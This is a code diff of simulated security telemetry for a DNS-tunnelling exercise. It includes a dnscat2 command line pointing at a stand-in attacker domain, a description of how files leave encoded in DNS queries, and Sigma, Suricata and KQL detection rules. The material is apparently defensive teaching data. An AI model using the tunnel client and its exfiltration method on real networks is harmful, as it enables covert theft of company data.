@@ -1,147 +1,366 @@
 import type { TelemetryEvent } from '../types';
+import { BLOCKED_NAME, COMMAND_ANSWER, DATA_NAME, HELLO_ANSWER, HELLO_NAME, IDLE_NAME } from './samples';
+
+const zeek = (ts: string, uid: string, port: number, id: number, rtt: number, query: string, answer: string) =>
+  `{"ts":${ts},"uid":"${uid}","id.orig_h":"10.10.44.14","id.orig_p":${port},"id.resp_h":"10.10.2.53","id.resp_p":53,"proto":"udp","trans_id":${id},"rtt":${rtt},"query":"${query}","qclass":1,"qclass_name":"C_INTERNET","qtype":16,"qtype_name":"TXT","rcode":0,"rcode_name":"NOERROR","AA":false,"TC":false,"RD":true,"RA":true,"Z":0,"answers":["TXT ${answer.length} ${answer}"],"TTLs":[60.0],"rejected":false}`;
 
 export const DNS_TUNNELING_TELEMETRY: TelemetryEvent[] = [
   {
-    id: 'dnstun-evt-1',
+    id: 'dns-ev-1',
     no: 1,
     stageIndex: 1,
-    timestamp: '00:00.180',
-    sourceNodeId: 'wkstn_fin',
-    targetNodeId: 'dns_int',
-    sourceLabel: 'WKSTN-FIN-14 (PID 6248)',
-    targetLabel: 'DNS-INT-01 (UDP/53)',
+    timestamp: '00:00.000',
+    sourceNodeId: 'workstation',
+    targetNodeId: 'client_proc',
+    sourceLabel: 'WKSTN-FIN-14 (10.10.44.14)',
+    targetLabel: 'dnscat2.exe, PID 6120',
     sourceType: 'SYSMON',
-    protocolOrEventId: 'Sysmon EID 22 (DnsQuery)',
-    shortAction: 'HEX SUBDOMAIN BURST',
-    info: 'Sysmon Event ID 22 attributes rapid unique 56-char hex subdomain queries under *.cdn-metrics-sync.example to telemetry_sync.exe (PID 6248)',
-    sizeOrCode: '56 Chars',
+    protocolOrEventId: 'Sysmon event 1',
+    shortAction: 'TUNNEL CLIENT STARTS',
+    info: 'dnscat2.exe starts in the account of j.meyer. Its command line names the domain cdn-status.example and the record type TXT',
+    sizeOrCode: 'PID 6120',
+    severity: 'HIGH',
+    mitreId: 'T1132.001',
+    explanation:
+      'Event 1 records each new process with its command line. A renamed file would hide the program name, but the option --dns domain= would remain in the command line. How the file reached the workstation is not part of this scenario.',
+    rawLog: `Process Create:
+UtcTime: 2026-11-10 09:14:02.004
+ProcessId: 6120
+Image: C:\\Users\\j.meyer\\AppData\\Local\\Temp\\dnscat2.exe
+CommandLine: dnscat2.exe --dns domain=cdn-status.example,type=TXT
+User: CORP\\j.meyer
+IntegrityLevel: Medium
+ParentProcessId: 4408
+ParentImage: C:\\Windows\\explorer.exe`,
+    detectionRule: {
+      type: 'SIGMA',
+      title: 'DNS tunnel client by name or option',
+      ruleCode: `title: DNS tunnel client by name or option
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  name:
+    Image|contains: '\\dnscat2'
+  option:
+    CommandLine|contains|all:
+      - '--dns'
+      - 'domain='
+  condition: name or option
+level: high`,
+      mitigation:
+        'Allow programs only from approved folders, so a file in a Temp folder cannot start. The public Sigma rule 98a96a5a-64a0-4c42-92c5-489da3866cb0 looks for the program name.',
+    },
+  },
+  {
+    id: 'dns-ev-2',
+    no: 2,
+    stageIndex: 1,
+    timestamp: '00:00.412',
+    sourceNodeId: 'client_proc',
+    targetNodeId: 'resolver',
+    sourceLabel: 'dnscat2.exe, PID 6120',
+    targetLabel: 'DNS-INT-01 (10.10.2.53)',
+    sourceType: 'NETWORK',
+    protocolOrEventId: 'Zeek dns.log',
+    shortAction: 'BYTES BECOME A NAME',
+    info: 'The first question has a name of 167 characters. Three labels carry the 73 bytes of the first message as hexadecimal text',
+    sizeOrCode: '167 characters',
+    severity: 'HIGH',
+    mitreId: 'T1132.001',
+    explanation:
+      'The labels have 60, 60 and 26 characters. Together they are 146 hexadecimal characters, which is 73 bytes. This first message contains the public key of the client, from which both sides later calculate their session keys.',
+    rawLog: zeek('1794302042.412', 'CdT5sX1u8Kq0bLwR9f', 53412, 21044, 0.047, HELLO_NAME, HELLO_ANSWER),
+    detectionRule: {
+      type: 'SIGMA',
+      title: 'DNS name with long hexadecimal labels',
+      ruleCode: `title: DNS name with long hexadecimal labels
+logsource:
+  category: dns
+detection:
+  selection:
+    query|re: '^([0-9a-f]{60}\\.)+[0-9a-f]{2,60}\\.'
+  condition: selection
+level: medium`,
+      mitigation:
+        'The pattern matches the hexadecimal form of dnscat2. Other tools use other alphabets, so combine it with a rule that counts names per domain.',
+    },
+  },
+  {
+    id: 'dns-ev-3',
+    no: 3,
+    stageIndex: 2,
+    timestamp: '00:00.415',
+    sourceNodeId: 'client_proc',
+    targetNodeId: 'sensors',
+    sourceLabel: 'dnscat2.exe, PID 6120',
+    targetLabel: 'Sysmon on WKSTN-FIN-14',
+    sourceType: 'SYSMON',
+    protocolOrEventId: 'Sysmon event 3',
+    shortAction: 'OWN PACKET TO PORT 53',
+    info: 'Event 3 names dnscat2.exe as the process that sends UDP packets to 10.10.2.53, port 53. Event 22 has no entry for its names',
+    sizeOrCode: 'UDP 53',
     severity: 'HIGH',
     mitreId: 'T1071.004',
     explanation:
-      'Constrained by IETF RFC 1035 (max 63 octets per label, 253 characters total FQDN), the covert client packs encoded file slices into unique leftmost subdomain labels. Sysmon Event ID 22 maps each high-entropy lookup directly to the originating binary path and PID.',
-    rawLog: `Sysmon EventID=22 (DnsQuery) | Computer=WKSTN-FIN-14.corp.example
-ProcessId=6248 | Image=C:\\ProgramData\\SyncCache\\telemetry_sync.exe | User=CORP\\m.reynolds
-QueryName=4a9f2c8e1b7d3a049c5e21f8b6d04a1e7c9b3d52a8f0e14c6b2d9a01.s14.cdn-metrics-sync.example
-QueryStatus=0 | QueryResults=type: 16 "v=ok;seq=042;ack=9f2c"`,
+      'On Windows, questions through the system functions are normally sent by svchost.exe with the service Dnscache. Another program that talks to port 53 itself is unusual. Event 3 is disabled by default and must be switched on in the Sysmon configuration.',
+    rawLog: `Network connection detected:
+UtcTime: 2026-11-10 09:14:02.415
+ProcessId: 6120
+Image: C:\\Users\\j.meyer\\AppData\\Local\\Temp\\dnscat2.exe
+User: CORP\\j.meyer
+Protocol: udp
+Initiated: true
+SourceIp: 10.10.44.14
+SourcePort: 53412
+DestinationIp: 10.10.2.53
+DestinationPort: 53
+DestinationPortName: domain`,
     detectionRule: {
       type: 'SIGMA',
-      title: 'Non-Browser Process Generating High-Entropy Long DNS Queries (Sysmon EID 22)',
-      ruleCode: `title: Suspicious Long Subdomain DNS Queries From Non-Browser Binary
-status: stable
+      title: 'Program other than the DNS service talks to port 53',
+      ruleCode: `title: Program other than the DNS service talks to port 53
 logsource:
-  category: dns_query
+  category: network_connection
   product: windows
 detection:
   selection:
-    EventID: 22
-    QueryName|re: '^[a-f0-9]{40,63}\\.'
-  filter_browsers:
-    Image|endswith:
-      - '\\chrome.exe'
-      - '\\msedge.exe'
-      - '\\firefox.exe'
-  condition: selection and not filter_browsers
-level: high`,
+    DestinationPort: 53
+    Initiated: 'true'
+  filter:
+    Image|endswith: '\\svchost.exe'
+  condition: selection and not filter
+level: medium`,
       mitigation:
-        'Enable Sysmon Event ID 22 fleet-wide and baseline process-to-domain lookup profiles on segmented finance and server VLANs.',
+        'Browsers and administration tools such as nslookup.exe also do this. Keep a short list of the ones you expect and examine the rest.',
     },
   },
   {
-    id: 'dnstun-evt-2',
-    no: 2,
-    stageIndex: 2,
-    timestamp: '00:02.412',
-    sourceNodeId: 'dns_int',
-    targetNodeId: 'ext_ns',
-    sourceLabel: 'DNS-INT-01 (10.10.2.53)',
-    targetLabel: 'Rogue Auth NS (198.51.100.77)',
-    sourceType: 'NETWORK',
-    protocolOrEventId: 'Zeek dns.log (TXT · TTL=0)',
-    shortAction: 'UNCACHED NS RELAY',
-    info: 'Internal resolver DNS-INT-01 forwards unique uncached TXT queries across the perimeter to ns1.cdn-metrics-sync.example receiving TTL=0 encoded replies',
-    sizeOrCode: 'TTL=0.0',
-    severity: 'CRITICAL',
-    mitreId: 'T1048.003',
-    explanation:
-      'Because every subdomain label is unique and the external authoritative name server responds with TTL=0.0, DNS-INT-01 cannot cache lookups and unintentionally acts as a bidirectional exfiltration and command relay across a segmented perimeter.',
-    rawLog: `# Zeek dns.log (Recursive -> External Authoritative NS)
-id.orig_h=10.10.2.53 (DNS-INT-01) -> id.resp_h=198.51.100.77:53 (UDP)
-qtype_name=TXT | rcode_name=NOERROR | TTLs=[0.0]
-query=7e3d19a4c5b20f8e1a6c4d92b0e57f13a8c4e29d1b6f0a5c8d3e14.s14.cdn-metrics-sync.example
-answers=["v=ok;seq=043;cmd=c3RhZ2VfY2h1bmtfNDQ="]`,
-    detectionRule: {
-      type: 'SURICATA',
-      title: 'Excessive Long Subdomain DNS TXT Queries to External Authoritative NS',
-      ruleCode: `alert dns $HOME_NET any -> $EXTERNAL_NET 53 (msg:"DFIR Potential Covert DNS Tunneling Long TXT Subdomain"; dns.query; content:"."; pcre:"/^[a-z0-9]{42,63}\\./i"; sid:2048102; rev:2;)`,
-      mitigation:
-        'Monitor recursive-to-authoritative resolver egress with Zeek dns.log and flag repeated TTL=0 TXT/CNAME exchanges toward newly observed domains.',
-    },
-  },
-  {
-    id: 'dnstun-evt-3',
-    no: 3,
-    stageIndex: 3,
-    timestamp: '00:45.905',
-    sourceNodeId: 'ext_ns',
-    targetNodeId: 'zeek_soc',
-    sourceLabel: 'Zeek Passive DNS Analytics',
-    targetLabel: 'SIEM-ENTROPY-408',
-    sourceType: 'IDS_ALERT',
-    protocolOrEventId: 'SIEM Entropy & NOD Rule',
-    shortAction: 'ENTROPY 4.41 SPIKE',
-    info: 'SOC analytics flag cdn-metrics-sync.example for 4.41 bits/byte Shannon entropy, 412 unique subdomains/min, 99.6% cache misses, and 4-day domain age',
-    sizeOrCode: '184 KB',
-    severity: 'CRITICAL',
-    mitreId: 'T1071.004',
-    explanation:
-      'Pairing five statistical features—Shannon entropy (> 3.9), long leftmost labels (> 38 chars), > 85% cache-miss ratio, high TXT proportion, and Newly Observed Domain age (< 30 days)—unmasks covert tunnels regardless of encoding while eliminating CDN false positives.',
-    rawLog: `Alert=DNS_TUNNELING_HIGH_ENTROPY_EXFIL | Rule=SIEM-ENTROPY-408
-ApexDomain=cdn-metrics-sync.example (Newly Observed Domain: 4 days)
-SourceHost=WKSTN-FIN-14 (10.10.44.14) | Process=telemetry_sync.exe (PID 6248)
-UniqueSubdomains_60s=412 (CacheHitRatio=0.4%) | AvgLeftLabel=56 chars
-ShannonEntropy=4.41 bits/byte | RecordTypes=TXT(78%), CNAME(22%) | EstExfil=184 KB`,
-    detectionRule: {
-      type: 'KQL',
-      title: 'Detect High-Volume Unique Subdomain DNS Tunneling by Apex Domain',
-      ruleCode: `DnsEvents
-| where QueryType in ("TXT", "CNAME", "NULL", "A")
-| extend Apex = extract(@"([^\\.]+\\.[^\\.]+)$", 1, Name), LeftLabel = tostring(split(Name, ".")[0])
-| summarize UniqueQueries=dcount(Name), AvgLabelLen=avg(strlen(LeftLabel)) by ClientIP, Apex
-| where UniqueQueries > 150 and AvgLabelLen > 38`,
-      mitigation:
-        'Correlate passive DNS entropy scoring with Newly Observed Domain (NOD) threat feeds and Sysmon Event ID 22 for zero-ambiguity P1 alerting.',
-    },
-  },
-  {
-    id: 'dnstun-evt-4',
+    id: 'dns-ev-4',
     no: 4,
-    stageIndex: 4,
-    timestamp: '01:15.044',
-    sourceNodeId: 'zeek_soc',
-    targetNodeId: 'rpz_sinkhole',
-    sourceLabel: 'DNS-INT-01 RPZ & Firewall',
-    targetLabel: 'Sinkhole 10.255.255.53',
-    sourceType: 'NETWORK',
-    protocolOrEventId: 'RPZ Sinkhole + Port 53/853 Lock',
-    shortAction: 'RPZ SINKHOLE DROP',
-    info: 'Defenders sinkhole *.cdn-metrics-sync.example via DNS RPZ to 10.255.255.53, deny direct workstation UDP/53, TCP/53 & DoT/DoH, and isolate WKSTN-FIN-14',
-    sizeOrCode: 'BLOCKED',
+    stageIndex: 2,
+    timestamp: '00:01.120',
+    sourceNodeId: 'workstation',
+    targetNodeId: 'resolver',
+    sourceLabel: 'OUTLOOK.EXE on WKSTN-FIN-14',
+    targetLabel: 'DNS-INT-01 (10.10.2.53)',
+    sourceType: 'SYSMON',
+    protocolOrEventId: 'Sysmon event 22',
+    shortAction: 'NORMAL QUESTION',
+    info: 'OUTLOOK.EXE asks for mail.corp.example through Windows. Event 22 records the name, the answer and the process',
+    sizeOrCode: 'Status 0',
     severity: 'INFO',
     mitreId: 'T1071.004',
     explanation:
-      'DNS Response Policy Zones (RPZ) sever both exfiltration and TXT C2 polling across the entire enterprise in milliseconds, while blocking direct workstation port 53/853 and public DoH prevents malware from bypassing corporate resolvers.',
-    rawLog: `Action=RPZ_SINKHOLE_ENFORCED | Zone=rpz.threat-intel.corp
-Rule=*.cdn-metrics-sync.example -> A 10.255.255.53 (Local Sinkhole)
-FirewallPolicy=DENY outbound UDP/53, TCP/53, TCP/853 & Public DoH from Workstation VLANs
-EndpointContainment=WKSTN-FIN-14 isolated; telemetry_sync.exe (PID 6248) quarantined`,
+      'This is the comparison. Event 22 works for programs that use the Windows function family DnsQuery. The absence of an entry therefore does not prove that a program asked nothing.',
+    rawLog: `Dns query:
+UtcTime: 2026-11-10 09:14:03.120
+ProcessId: 7764
+QueryName: mail.corp.example
+QueryStatus: 0
+QueryResults: ::ffff:10.10.2.80;
+Image: C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE
+User: CORP\\j.meyer`,
     detectionRule: {
       type: 'KQL',
-      title: 'Monitor RPZ Sinkhole Hits & Unauthorized Direct Outbound Port 53/853 Attempts',
-      ruleCode: `CommonSecurityLog
-| where DestinationPort in (53, 853) and SourceIP !in ("10.10.2.53", "10.10.2.54")
-| summarize BlockedAttempts=count() by SourceIP, DestinationIP, DestinationPort, DeviceAction`,
+      title: 'Names that the network saw and event 22 did not',
+      ruleCode: `// ZeekDns and SysmonDns are example names for your own tables.
+ZeekDns
+| where TimeGenerated > ago(1h) and SrcIp == "10.10.44.14"
+| distinct Query
+| join kind=leftanti (
+    SysmonDns
+    | where TimeGenerated > ago(1h) and Computer == "WKSTN-FIN-14"
+    | distinct QueryName
+  ) on $left.Query == $right.QueryName`,
       mitigation:
-        'Enforce mandatory internal DNS resolver mediation, deploy RPZ threat feeds (including Newly Observed Domains), and capture volatile memory on isolated hosts.',
+        'Compare both logs for a suspicious computer. Names that exist only in the network log come from a program with its own DNS code.',
+    },
+  },
+  {
+    id: 'dns-ev-5',
+    no: 5,
+    stageIndex: 3,
+    timestamp: '00:01.562',
+    sourceNodeId: 'resolver',
+    targetNodeId: 'attacker_ns',
+    sourceLabel: 'DNS-INT-01 (10.10.2.53)',
+    targetLabel: 'Name server 198.51.100.77',
+    sourceType: 'NETWORK',
+    protocolOrEventId: 'Zeek conn.log at the internet link',
+    shortAction: 'RESOLVER CARRIES IT OUT',
+    info: 'DNS-INT-01 passes the question on to 198.51.100.77. At the internet link the source is the resolver, not the workstation',
+    sizeOrCode: 'UDP 53',
+    severity: 'MEDIUM',
+    mitreId: 'T1071.004',
+    explanation:
+      'Each name is new, so the resolver has no stored answer and must ask outside. A sensor that listens only at the internet link sees the resolver as source. To find the workstation, a sensor in front of the resolver or the query log of the resolver is needed.',
+    rawLog: `{"ts":1794302043.562,"uid":"CkP2vQ4mZt7Yh1sNe3","id.orig_h":"10.10.2.53","id.orig_p":41877,"id.resp_h":"198.51.100.77","id.resp_p":53,"proto":"udp","service":"dns","duration":0.041,"orig_bytes":71,"resp_bytes":118,"conn_state":"SF"}`,
+    detectionRule: {
+      type: 'KQL',
+      title: 'Rarely used external name server with much traffic',
+      ruleCode: `// ZeekConn is an example name for your own table.
+ZeekConn
+| where TimeGenerated > ago(1d) and SrcIp == "10.10.2.53" and DstPort == 53
+| summarize Questions = count(), Bytes = sum(OrigBytes) by DstIp
+| where Questions > 200
+| order by Bytes desc`,
+      mitigation: 'Compare the list with the previous weeks. A new address with many questions deserves a look at the names that were asked.',
+    },
+  },
+  {
+    id: 'dns-ev-6',
+    no: 6,
+    stageIndex: 3,
+    timestamp: '17:05.210',
+    sourceNodeId: 'attacker_ns',
+    targetNodeId: 'resolver',
+    sourceLabel: 'Name server 198.51.100.77',
+    targetLabel: 'DNS-INT-01, on to dnscat2.exe',
+    sourceType: 'NETWORK',
+    protocolOrEventId: 'Zeek dns.log',
+    shortAction: 'TXT BRINGS A COMMAND',
+    info: 'The answer to a short idle question contains 104 hexadecimal characters. They are the encrypted command DOWNLOAD with a file path',
+    sizeOrCode: 'TXT 104',
+    severity: 'CRITICAL',
+    mitreId: 'T1071.004',
+    explanation:
+      'Usual idle answers of this session have 34 characters. The longer one carries 35 bytes of a command: length, number, type and the path C:\\Finance\\payments-q4.csv. In the log only the length is visible, because the content is encrypted.',
+    rawLog: zeek('1794303067.210', 'CdT5sX1u8Kq0bLwR9f', 53412, 28120, 0.048, IDLE_NAME, COMMAND_ANSWER),
+    detectionRule: {
+      type: 'SIGMA',
+      title: 'TXT answer with long hexadecimal text',
+      ruleCode: `title: TXT answer with long hexadecimal text
+logsource:
+  product: zeek
+  service: dns
+detection:
+  selection:
+    qtype_name: TXT
+    answers|re: 'TXT [0-9]+ [0-9a-f]{64,}'
+  condition: selection
+level: medium`,
+      mitigation:
+        'TXT records also carry mail settings such as SPF and DKIM. Those questions come from mail servers and not from a workstation in the finance department.',
+    },
+  },
+  {
+    id: 'dns-ev-7',
+    no: 7,
+    stageIndex: 3,
+    timestamp: '17:05.260',
+    sourceNodeId: 'client_proc',
+    targetNodeId: 'resolver',
+    sourceLabel: 'dnscat2.exe, PID 6120',
+    targetLabel: 'DNS-INT-01 (10.10.2.53)',
+    sourceType: 'NETWORK',
+    protocolOrEventId: 'Zeek dns.log',
+    shortAction: 'FILE LEAVES IN NAMES',
+    info: 'One of 500 questions. Its name has 228 characters and carries 86 bytes of the answer to the command',
+    sizeOrCode: '228 characters',
+    severity: 'CRITICAL',
+    mitreId: 'T1041',
+    explanation:
+      'The file has 42,992 bytes. With 8 bytes of command header that makes 43,000 bytes, or 500 questions of 86 bytes. The client sends the next one as soon as an answer arrives, so at 48 milliseconds per round trip the transfer takes about 24 seconds.',
+    rawLog: zeek('1794303067.260', 'CdT5sX1u8Kq0bLwR9f', 53412, 5917, 0.048, DATA_NAME, '9b47017c1e0c55b1e7d29403d2a8f3419c'),
+    detectionRule: {
+      type: 'SURICATA',
+      title: 'Many very long DNS names from one computer',
+      ruleCode: `alert dns $HOME_NET any -> any 53 (msg:"LOCAL many long DNS names from one host"; dns.query; bsize:>150; threshold:type both, track by_src, count 20, seconds 60; classtype:bad-unknown; sid:1000711; rev:1;)`,
+      mitigation: 'Names of more than 150 characters are rare. The threshold reports a computer only when at least 20 of them appear within a minute.',
+    },
+  },
+  {
+    id: 'dns-ev-8',
+    no: 8,
+    stageIndex: 3,
+    timestamp: '31:00.000',
+    sourceNodeId: 'resolver',
+    targetNodeId: 'sensors',
+    sourceLabel: 'DNS-INT-01, questions of 15 minutes',
+    targetLabel: 'SIEM rule',
+    sourceType: 'IDS_ALERT',
+    protocolOrEventId: 'Counted from Zeek dns.log',
+    shortAction: 'COUNT PER DOMAIN',
+    info: 'The rule reports a computer above 200 names in 15 minutes. WKSTN-FIN-14 asked for 1336 different names below cdn-status.example',
+    sizeOrCode: '1336 names',
+    severity: 'HIGH',
+    mitreId: 'T1041',
+    explanation:
+      'No single name proves a tunnel. The combination does: many different names below one domain, long names, one record type and one computer. Content delivery networks and reputation lookups of security products also create many unusual names, so the rule needs a list of known exceptions.',
+    rawLog: `rule=dns-unique-names window=2026-11-10T09:30:00Z/2026-11-10T09:45:00Z src=10.10.44.14 domain=cdn-status.example unique_names=1336 names_over_150_chars=500 qtype=TXT`,
+    detectionRule: {
+      type: 'KQL',
+      title: 'Many different names below one domain',
+      ruleCode: `// ZeekDns is an example name for your own table.
+ZeekDns
+| extend Labels = split(Query, ".")
+| extend Domain = strcat(Labels[-2], ".", Labels[-1])
+| summarize Names = dcount(Query), MeanLength = avg(strlen(Query)), Types = make_set(QtypeName)
+    by SrcIp, Domain, bin(TimeGenerated, 15m)
+| where Names > 200 and MeanLength > 50`,
+      mitigation:
+        'Exclude known delivery networks by name and look at every new exception. For domains such as co.uk the last two labels are not enough, so use a public suffix list there.',
+    },
+  },
+  {
+    id: 'dns-ev-9',
+    no: 9,
+    stageIndex: 4,
+    timestamp: '72:38.118',
+    sourceNodeId: 'resolver',
+    targetNodeId: 'client_proc',
+    sourceLabel: 'DNS-INT-01 (policy zone)',
+    targetLabel: 'dnscat2.exe, PID 6120',
+    sourceType: 'SERVER_LOG',
+    protocolOrEventId: 'BIND log, category rpz',
+    shortAction: 'NAME REFUSED',
+    info: 'The policy zone matches *.cdn-status.example. The client receives NXDOMAIN, and the question does not leave the company',
+    sizeOrCode: 'NXDOMAIN',
+    severity: 'INFO',
+    mitreId: 'T1071.004',
+    explanation:
+      'By default BIND first asks outside and applies the policy afterwards. The data in the name would then still leave. With qname-wait-recurse no the rule for the name is applied before any question goes out.',
+    rawLog: `10-Nov-2026 10:26:40.118 rpz: info: client @0x7f2c58014c68 10.10.44.14#53412 (${BLOCKED_NAME}): rpz QNAME NXDOMAIN rewrite ${BLOCKED_NAME}/TXT/IN via ${BLOCKED_NAME}.rpz.corp.example`,
+    detectionRule: {
+      type: 'SIGMA',
+      title: 'Computer asks for a blocked name',
+      ruleCode: `title: Computer asks for a blocked name
+logsource:
+  product: bind
+  service: rpz
+detection:
+  keywords:
+    - 'NXDOMAIN rewrite'
+  condition: keywords
+level: high`,
+      mitigation: 'Every hit names a computer on which a tunnel client may still be running. Examine it, because the policy zone stops the names and not the program.',
+    },
+  },
+  {
+    id: 'dns-ev-10',
+    no: 10,
+    stageIndex: 4,
+    timestamp: '87:12.000',
+    sourceNodeId: 'workstation',
+    targetNodeId: 'edge_fw',
+    sourceLabel: 'WKSTN-FIN-14 (test of the responders)',
+    targetLabel: 'FW-EDGE-01',
+    sourceType: 'SERVER_LOG',
+    protocolOrEventId: 'Firewall log',
+    shortAction: 'DIRECT WAY CLOSED',
+    info: 'The responders ask 198.51.100.77 directly as a test. FW-EDGE-01 drops the packet, because only DNS-INT-01 may use port 53',
+    sizeOrCode: 'UDP 53',
+    severity: 'INFO',
+    mitreId: 'T1071.004',
+    explanation:
+      'dnscat2 has an option for direct questions to its own server. Until this rule was set, direct questions on port 53 could pass the firewall, so the client could have gone around the resolver and its policy zone. Port 853 is closed as well, and browsers get a policy against DNS over HTTPS.',
+    rawLog: `Nov 10 10:41:14 FW-EDGE-01 kernel: DNS-DENY IN=lan0 OUT=wan0 SRC=10.10.44.14 DST=198.51.100.77 LEN=64 TOS=0x00 PREC=0x00 TTL=127 ID=51208 PROTO=UDP SPT=58821 DPT=53 LEN=44`,
+    detectionRule: {
+      type: 'SURICATA',
+      title: 'DNS that does not go to the company resolver',
+      ruleCode: `alert udp [$HOME_NET,!10.10.2.53] any -> $EXTERNAL_NET 53 (msg:"LOCAL DNS to external server from client"; threshold:type limit, track by_src, count 1, seconds 300; classtype:policy-violation; sid:1000712; rev:1;)`,
+      mitigation: 'Drop port 53 and port 853 to the internet for every computer except the company resolvers, over UDP and TCP and for IPv4 and IPv6.',
     },
   },
 ];
